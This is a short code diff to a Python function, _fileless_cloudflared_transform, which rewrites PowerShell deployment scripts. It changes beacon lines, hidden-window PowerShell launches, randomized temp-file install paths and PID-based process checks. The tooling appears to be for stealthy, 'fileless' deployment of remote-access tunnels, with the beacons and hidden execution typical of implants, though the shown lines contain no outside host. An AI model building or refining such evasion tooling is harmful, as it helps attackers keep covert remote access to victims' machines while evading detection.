@@ -427,10 +427,6 @@ def _fileless_cloudflared_transform(text, filepath):
             "Beacon 'done'",
             text, flags=re.DOTALL,
         )
-        text = text.replace(
-            "Beacon 'first-exec'\n",
-            "Beacon 'first-exec'\n"
-        )
         text = re.sub(
             r"(Start-Process 'powershell\.exe' -WindowStyle Hidden -ArgumentList .+)\n",
             r"\1\n"
@@ -446,7 +442,7 @@ def _fileless_cloudflared_transform(text, filepath):
         )
         text = text.replace(
             '$InstallPath = "$env:PUBLIC\\rmm-$Tool.ps1"',
-            "$InstallPath = Join-Path $env:TEMP ([System.IO.Path]::GetRandomFileName() + '.tmp')",
+            "$InstallPath = Join-Path $env:TEMP ([System.IO.Path]::GetRandomFileName())",
         )
         text = text.replace(
             '. $InstallPath',
@@ -476,8 +472,8 @@ def _fileless_cloudflared_transform(text, filepath):
         '-RedirectStandardError $LogFile -PassThru',
     )
     text = text.replace(
-        "Get-Process -Name $Check -ErrorAction SilentlyContinue",
-        "Get-Process -Id $proc.Id -ErrorAction SilentlyContinue",
+        "if (-not (Get-Process -Name $Check -ErrorAction SilentlyContinue))",
+        "if (-not (Get-Process -Id $proc.Id -ErrorAction SilentlyContinue))",
     )
     text = text.replace(
         "Add-Content $Log \"$(Get-Date -f s)  launched $Desc\"",
